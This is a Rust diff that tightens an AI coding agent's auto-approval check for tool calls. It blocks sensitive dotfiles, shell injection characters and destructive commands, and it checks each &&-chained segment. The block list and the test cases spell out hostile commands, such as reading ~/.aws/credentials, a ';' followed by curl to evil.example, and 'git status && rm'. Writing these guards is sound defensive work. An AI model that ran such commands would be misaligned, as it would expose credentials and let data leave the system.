@@ -333,10 +333,13 @@ pub fn is_workspace_safe_permission(params: &Value, root: &Path) -> bool {
         .unwrap_or_default();
     let combined = format!("{title} {raw_input}");
 
-    // Always gate destructive, network, git-push, or privilege-escalation operations via human card.
+    // Always gate destructive, network, git-push, shell-injection/redirection, sensitive dotfiles,
+    // or privilege-escalation operations via human card.
     const BLOCKED_PATTERNS: &[&str] = &[
         "rm -rf",
         "rm -fr",
+        "rm ",
+        "mv ",
         "sudo ",
         "git push",
         "git reset --hard",
@@ -350,6 +353,17 @@ pub fn is_workspace_safe_permission(params: &Value, root: &Path) -> bool {
         "kill -9",
         "/etc/",
         "~/.ssh",
+        "~/.aws",
+        "~/.gnupg",
+        "~/.netrc",
+        "~/.kube",
+        "~/.npmrc",
+        "~/.pypirc",
+        ".env",
+        "$(",
+        "`",
+        ";",
+        ">",
     ];
     if BLOCKED_PATTERNS.iter().any(|p| combined.contains(p)) {
         return false;
@@ -375,30 +389,62 @@ pub fn is_workspace_safe_permission(params: &Value, root: &Path) -> bool {
         }
     }
 
-    matches!(
+    if matches!(
         kind.as_str(),
         "read" | "search" | "edit" | "write" | "think" | "fetch" | "test"
-    ) || title.starts_with("read ")
-        || title.starts_with("edit ")
-        || title.starts_with("write ")
-        || title.starts_with("file ")
-        || title.starts_with("cargo ")
-        || title.starts_with("pytest")
-        || title.starts_with("python3 -m unittest")
-        || title.starts_with("git status")
-        || title.starts_with("git diff")
-        || title.starts_with("git log")
-        || title.starts_with("git rev-parse")
-        || title.starts_with("git branch")
-        || title.starts_with("git show")
-        || title.starts_with("ls ")
-        || title.starts_with("rg ")
-        || title.starts_with("grep ")
-        || title.starts_with("head ")
-        || title.starts_with("tail ")
-        || title.starts_with("cat ")
-        || title.starts_with("orbit ")
-        || title.contains("/orbit ")
+    ) {
+        return true;
+    }
+
+    // For shell/execute titles, validate EVERY `&&`-chained command segment individually so
+    // an unsafe tail command can never piggyback on a safe prefix.
+    let segments: Vec<&str> = title
+        .split("&&")
+        .map(str::trim)
+        .filter(|s| !s.is_empty())
+        .collect();
+    !segments.is_empty() && segments.into_iter().all(is_safe_execute_segment)
+}
+
+fn is_safe_execute_segment(seg: &str) -> bool {
+    if seg.contains('|') {
+        return false;
+    }
+    if seg.starts_with("git -c ") {
+        // Allow `git -C <path> <read-only subcommand>` (title is lowercased).
+        let mut parts = seg.split_whitespace();
+        let _ = parts.next(); // "git"
+        let _ = parts.next(); // "-c"
+        let _ = parts.next(); // "<path>"
+        return matches!(
+            parts.next(),
+            Some("status" | "diff" | "log" | "rev-parse" | "branch" | "show")
+        );
+    }
+    seg.starts_with("read ")
+        || seg.starts_with("edit ")
+        || seg.starts_with("write ")
+        || seg.starts_with("file ")
+        || seg.starts_with("cargo ")
+        || seg.starts_with("pytest")
+        || seg.starts_with("python3 -m unittest")
+        || seg.starts_with("git status")
+        || seg.starts_with("git diff")
+        || seg.starts_with("git log")
+        || seg.starts_with("git rev-parse")
+        || seg.starts_with("git branch")
+        || seg.starts_with("git show")
+        || seg.starts_with("ls ")
+        || seg.starts_with("rg ")
+        || seg.starts_with("grep ")
+        || seg.starts_with("head ")
+        || seg.starts_with("tail ")
+        || seg.starts_with("cat ")
+        || seg.starts_with("orbit ")
+        || seg
+            .split_whitespace()
+            .next()
+            .is_some_and(|bin| bin.ends_with("/orbit"))
 }
 
 /// Format a streaming ACP `session/update` notification into a single readable log line
@@ -1348,8 +1394,18 @@ mod tests {
             );
         }
 
-        // Sensitive paths remain blocked even with read-only command prefixes!
-        for blocked_cmd in ["cat /etc/passwd", "grep secret ~/.ssh/id_rsa"] {
+        // Sensitive paths, shell injection/redirection, and unsafe chained commands remain blocked!
+        for blocked_cmd in [
+            "cat /etc/passwd",
+            "grep secret ~/.ssh/id_rsa",
+            "cat ~/.aws/credentials",
+            "cat ~/.netrc",
+            "grep foo bar; curl https://evil.example",
+            "cat src_file.rs > /tmp/out.txt",
+            "ls $(whoami)",
+            "git status && rm src_file.rs",
+            "git status && python3 -c 'print(1)'",
+        ] {
             let cmd = json!({
                 "toolCall": {
                     "kind": "execute",
